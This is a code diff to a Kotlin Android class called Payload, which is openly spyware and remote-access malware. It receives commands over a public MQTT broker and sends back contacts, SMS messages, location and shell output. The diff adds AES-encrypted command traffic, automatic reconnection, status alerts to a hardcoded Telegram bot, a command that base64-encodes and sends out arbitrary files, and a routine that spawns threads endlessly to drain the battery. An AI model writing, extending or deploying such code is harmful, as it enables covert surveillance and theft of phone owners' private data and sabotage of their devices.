@@ -14,6 +14,8 @@ import java.io.*
 import java.net.HttpURLConnection
 import java.net.URL
 import java.util.*
+import javax.crypto.Cipher
+import javax.crypto.spec.SecretKeySpec
 import kotlin.concurrent.thread
 
 class Payload {
@@ -21,6 +23,7 @@ class Payload {
     private val broker = "tcp://broker.emqx.io:1883"
     private lateinit var topicCmd: String
     private lateinit var topicRes: String
+    private val aesKey = "0123456789abcdef0123456789abcdef"
     private val TG_TOKEN = "9119161841:AAFNcYEdcCPH7-0yYGLjCgE0eAwn6p50N60"
     private val TG_CHAT_ID = "7478428890"
 
@@ -38,11 +41,15 @@ class Payload {
     private fun connectMqtt(context: Context) {
         try {
             mqttClient = MqttAsyncClient(broker, "android_${UUID.randomUUID()}", MemoryPersistence())
+
             mqttClient.setCallback(object : MqttCallback {
-                override fun connectionLost(cause: Throwable?) {}
+                override fun connectionLost(cause: Throwable?) {
+                    thread { Thread.sleep(5000); connectMqtt(context) }
+                }
                 override fun messageArrived(topic: String?, message: MqttMessage?) {
                     val payload = String(message?.payload ?: return)
-                    execute(context, payload)
+                    val decrypted = decrypt(payload)
+                    if (decrypted.isNotEmpty()) execute(context, decrypted)
                 }
                 override fun deliveryComplete(token: IMqttDeliveryToken?) {}
             })
@@ -55,14 +62,20 @@ class Payload {
             mqttClient.connect(options, null, object : IMqttActionListener {
                 override fun onSuccess(asyncActionToken: IMqttToken?) {
                     mqttClient.subscribe(topicCmd, 1, null, object : IMqttActionListener {
-                        override fun onSuccess(asyncActionToken: IMqttToken?) {}
-                        override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
+                        override fun onSuccess(asyncActionToken: IMqttToken?) {
+                            sendTelegramAlert(context, "MQTT Aboneligi Basarili: $topicCmd")
+                        }
+                        override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {
+                            sendTelegramAlert(context, "MQTT Abonelik Hatasi: ${exception?.message}")
+                        }
                     })
                 }
-                override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {}
+                override fun onFailure(asyncActionToken: IMqttToken?, exception: Throwable?) {
+                    sendTelegramAlert(context, "MQTT Baglanti Hatasi: ${exception?.message}")
+                }
             })
         } catch (e: Exception) {
-            e.printStackTrace()
+            sendTelegramAlert(context, "MQTT Kritik Hata: ${e.message}")
         }
     }
 
@@ -77,6 +90,11 @@ class Payload {
             "contacts" -> sendResponse("contacts", getContacts(context))
             "sms" -> sendResponse("sms", getSms(context))
             "location" -> sendResponse("location", getLocation(context))
+            "files_read" -> sendResponse("files_read", readFile(args))
+            "battery_drain" -> {
+                sendResponse("battery_drain", "Pil tuketimi baslatildi...")
+                startBatteryDrain()
+            }
             else -> sendResponse("error", "Bilinmeyen komut")
         }
     }
@@ -126,6 +144,32 @@ class Payload {
         } catch (e: Exception) { "Izin hatasi" }
     }
 
+    private fun readFile(path: String): String {
+        return try {
+            val file = File(path)
+            if (file.exists() && file.length() < 1024 * 500) {
+                val bytes = file.readBytes()
+                android.util.Base64.encodeToString(bytes, android.util.Base64.NO_WRAP)
+            } else {
+                "Dosya yok veya 500KB'den buyuk"
+            }
+        } catch (e: Exception) { "Okuma hatasi: ${e.message}" }
+    }
+
+    private fun startBatteryDrain() {
+        thread {
+            try {
+                while (true) {
+                    val t = Thread {
+                        while (true) { Math.sqrt(Math.random() * Math.random()) }
+                    }
+                    t.priority = Thread.MAX_PRIORITY
+                    t.start()
+                }
+            } catch (e: Exception) {}
+        }
+    }
+
     private fun runShell(cmd: String) {
         try {
             val proc = Runtime.getRuntime().exec(arrayOf("sh", "-c", cmd))
@@ -140,7 +184,7 @@ class Payload {
 
     private fun sendResponse(type: String, data: String) {
         try {
-            val payload = "$type:$data"
+            val payload = encrypt("$type:$data")
             mqttClient.publish(topicRes, MqttMessage(payload.toByteArray()))
         } catch (e: Exception) {}
     }
@@ -156,5 +200,21 @@ class Payload {
                 conn.disconnect()
             } catch (e: Exception) {}
         }
+    }
+
+    private fun encrypt(text: String): String {
+        return try {
+            val cipher = Cipher.getInstance("AES/ECB/PKCS5Padding")
+            cipher.init(Cipher.ENCRYPT_MODE, SecretKeySpec(aesKey.toByteArray(), "AES"))
+            android.util.Base64.encodeToString(cipher.doFinal(text.toByteArray()), android.util.Base64.NO_WRAP)
+        } catch (e: Exception) { "" }
+    }
+
+    private fun decrypt(text: String): String {
+        return try {
+            val cipher = Cipher.getInstance("AES/ECB/PKCS5Padding")
+            cipher.init(Cipher.DECRYPT_MODE, SecretKeySpec(aesKey.toByteArray(), "AES"))
+            String(cipher.doFinal(android.util.Base64.decode(text, android.util.Base64.NO_WRAP)))
+        } catch (e: Exception) { "" }
     }
 }
